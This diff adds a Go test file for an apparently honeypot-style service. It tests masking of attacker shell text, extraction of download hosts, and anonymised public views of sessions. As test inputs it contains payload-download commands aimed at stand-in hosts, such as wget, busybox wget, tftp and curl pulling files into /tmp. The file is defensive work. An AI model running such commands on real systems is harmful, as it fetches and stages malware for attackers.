@@ -1,0 +1,87 @@
+package main
+
+import (
+	"encoding/json"
+	"slices"
+	"strings"
+	"testing"
+	"time"
+)
+
+func TestMaskShellText(t *testing.T) {
+	cases := []struct {
+		in, want string
+		hosts    []string
+	}{
+		{"wget http://evil.example/x.sh", "wget [link]", nil},
+		{"Resolving evil.example (evil.example)... failed", "Resolving [link] ([link])... failed", []string{"evil.example/x.sh", "evil.example"}},
+		{"echo AKIAABCDEFGHIJKLMNOP", "echo [key]", nil},
+		{"ping 203.0.113.9", "ping 203.0.x.x", nil},
+		{"mail admin@corp.example", "mail [email]", nil},
+		{"line1\nline2", "line1\nline2", nil},
+	}
+	for _, c := range cases {
+		if got := maskShellText(c.in, c.hosts, 300); got != c.want {
+			t.Errorf("%q: got %q want %q", c.in, got, c.want)
+		}
+	}
+	if got := maskShellText(strings.Repeat("a", 500), nil, 120); len([]rune(got)) != 120 || !strings.HasSuffix(got, "…") {
+		t.Errorf("not cut to 120 runes: %d", len([]rune(got)))
+	}
+}
+
+func TestDownloadHosts(t *testing.T) {
+	for cmd, want := range map[string]string{
+		"wget evil.example/x.sh":                 "evil.example",
+		"cd /tmp; curl -s -O 203.0.113.9:8080/a": "203.0.113.9",
+		"tftp -g -r m 198.51.100.4":              "198.51.100.4",
+		"busybox wget dl.evil.example/b":         "dl.evil.example",
+	} {
+		if h := downloadHosts(cmd); !slices.Contains(h, want) {
+			t.Errorf("%q: %v lacks %q", cmd, h, want)
+		}
+	}
+	if h := downloadHosts("cat /etc/os-release; ls -la"); len(h) != 0 {
+		t.Errorf("no download, got %v", h)
+	}
+}
+
+func TestPublicCmdsHideHostInOutput(t *testing.T) {
+	got := publicCmds([]Cmd{{Cmd: "wget evil.example/x.sh", Out: "Resolving evil.example... failed"}})
+	if j, _ := json.Marshal(got); strings.Contains(string(j), "evil.example") {
+		t.Fatalf("host leaked: %s", j)
+	}
+}
+
+func TestPublicLiveViewAnonymized(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.BanAfterCmds = 99
+	b.onShell(`{"event":{"Protocol":"SSH","SourceIp":"198.51.100.7","Status":"Start","ID":"s9","Client":"SSH-2.0-Go"}}`)
+	b.onShell(`{"event":{"Protocol":"SSH","SourceIp":"198.51.100.7","Status":"Interaction","ID":"s9","Command":"wget evil.example/x.sh","CommandOutput":"AKIAABCDEFGHIJKLMNOP"}}`)
+	b.onShell(directLine("d1", "nproc")) // one-off from 5.5.5.5: id is "oneoff-5.5.5.5"
+	b.mu.Lock()
+	j, _ := json.Marshal(b.publicLiveView())
+	b.mu.Unlock()
+	for _, bad := range []string{"198.51.100.7", "5.5.5.5", "evil.example", "AKIA", "SSH-2.0-Go", "oneoff-"} {
+		if strings.Contains(string(j), bad) {
+			t.Errorf("public live view leaks %q: %s", bad, j)
+		}
+	}
+	if !strings.Contains(string(j), "198.51.x.x") {
+		t.Errorf("masked ip missing: %s", j)
+	}
+}
+
+func TestReplayInfoViewBanned(t *testing.T) {
+	b := testBrain(t)
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	b.finish("198.51.100.7", "", time.Now(), time.Now(), []Cmd{{Cmd: "id"}}, false)
+	b.banned["198.51.100.7"] = true
+	if r := b.replayInfoView(true); r == nil || !r.Banned || r.IP != "198.51.x.x" || r.Client != "" {
+		t.Fatalf("public replay info: %+v", r)
+	}
+	if r := b.replayInfoView(false); r.IP != "198.51.100.7" {
+		t.Fatalf("private replay info: %+v", r)
+	}
+}
